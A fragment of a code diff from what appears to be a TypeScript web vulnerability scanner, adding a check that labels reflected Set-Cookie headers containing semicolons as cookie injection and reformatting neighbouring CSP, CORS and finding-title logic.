+  if (names.has("set-cookie") && chars.includes(";")) {
+    return "Cookie Injection";
+  }
   if (
     names.has("content-security-policy") &&
     (chars.includes(";") || chars.includes("'") || chars.includes("*"))
   ) {
     return "CSP Injection";
   }
-  if (names.has("access-control-allow-origin")) return "CORS Misconfiguration";
+  if (names.has("access-control-allow-origin")) {
+    return "CORS Misconfiguration";
+  }
   return undefined;
 }
 
@@ -1102,7 +1322,9 @@ export function buildFindingTitle(
   params: AnalyzedReflectedParameter[],
   hasLiteral: boolean,
 ): string {
-  if (!params.length) return "Encoded reflections (informational)";
+  if (!params.length) {
+    return "Encoded reflections (informational)";
+  }
 
   const sorted = [...params].sort(
     (a, b) => SEVERITY_ORDER[a.severity] - SEVERITY_ORDER[b.severity],
